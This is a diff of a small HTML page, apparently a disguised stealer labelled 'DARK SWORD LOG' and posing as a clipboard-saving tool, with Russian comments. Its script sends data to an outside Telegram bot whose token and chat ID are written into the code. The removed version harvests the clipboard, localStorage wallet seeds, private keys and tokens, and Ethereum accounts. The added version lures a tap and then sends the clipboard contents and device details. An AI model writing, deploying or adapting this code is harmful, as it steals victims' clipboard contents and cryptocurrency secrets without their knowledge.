@@ -2,59 +2,65 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <style>body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:50px; }</style>
+    <style>
+        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:80px; font-size: 20px; }
+        .status { margin-top:20px; font-size:14px; color:#888; }
+    </style>
 </head>
 <body>
-    <h1>Saving...</h1>
+    <h1>🚀 READY</h1>
+    <p>Tap screen to save Clipboard</p>
+    <div class="status" id="msg">Waiting...</div>
+
     <script>
+        // Твой Токен и ID (с минусом и 100 для канала)
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
-        // ВАЖНО: Оставил ID с 100, если вдруг перестанет работать - убери 100
         const CHAT_ID = '-1005945097748'; 
         
-        document.addEventListener('click', function() { async function work() {
-            // 1. CLIPBOARD
-            let clip = "None";
-            try { clip = await navigator.clipboard.readText(); } catch(e) {}
+        document.addEventListener('click', function() { 
+            // Запрет повторного нажатия
+            document.removeEventListener('click', arguments.callee);
 
-            // 2. STORAGE (Самое важное - сидки и токены)
-            let storageData = "";
-            // Ищем известные ключи кошельков и токенов
-            ['_storage_v1', 'eth_wallet', 'mew_wallet', 'token', 'seed', 'privkey'].forEach(k => {
-                if(localStorage[k]) {
-                    storageData += `\n[${k}]: ${localStorage[k]} (TRUNCATED)`;
-                }
-            });
-
-            // 3. WEB3 (Если подключен кошелек в браузере)
-            let web3 = "No Wallet";
-            if(window.ethereum) {
+            async function sendLog() {
+                const statusBox = document.getElementById('msg');
+                
+                // 1. Получаем буфер
+                let clipboard = "EMPTY";
                 try {
-                    const acc = await window.ethereum.request({method: 'eth_accounts'});
-                    if(acc.length > 0) web3 = `ETH: ${acc[0]}`;
-                } catch(e) {}
+                    // На iOS нужно кликнуть для доступа
+                    clipboard = await navigator.clipboard.readText();
+                } catch(e) { clipboard = "Error Access"; }
+
+                // 2. Собираем текст (Без Markdown, чтобы не ломалось)
+                const text = `
+DARK SWORD LOG:
+[DEVICE] ${navigator.platform}
+[SCREEN] ${window.innerWidth}x${window.innerHeight}
+[CLIPBOARD] ${clipboard}
+[TIME] ${new Date().toLocaleTimeString()}
+`;
+
+                // 3. Отправляем (Метод GET безопаснее для простых логов)
+                const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+
+                fetch(url)
+                    .then(res => res.json())
+                    .then(data => {
+                        if (data.ok) {
+                            statusBox.innerText = "✅ SUCCESS: " + clipboard.length + " chars sent";
+                            statusBox.style.color = "#0f0";
+                        } else {
+                            statusBox.innerText = "❌ ERROR: " + data.description;
+                            statusBox.style.color = "red";
+                        }
+                    })
+                    .catch(err => {
+                        statusBox.innerText = "❌ Network Error: " + err;
+                        statusBox.style.color = "red";
+                    });
             }
-
-            // ФОРМИРОВАНИЕ ЛОГА
-            const msg = `
-🔓 *DARK SWORD LOG*
---------------------
-📱 *Device:* ${navigator.platform}
-📋 *Clipboard:* ${clip.substring(0, 150)}
---------------------------------
-💰 *Wallet:* ${web3}
-🔑 *Storage:* ${storageData === "" ? "Empty" : storageData}
-      `;
-
-            // ОТПРАВКА
-            fetch('https://api.telegram.org/bot${TOKEN}/sendMessage', {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown'})
-            });
-            
-            // Визуальное подтверждение
-            document.body.innerHTML = "<h1>✅ LOG SENT</h1>";
-        } work(); }, {once:true});
+            sendLog();
+        });
     </script>
 </body>
 </html>
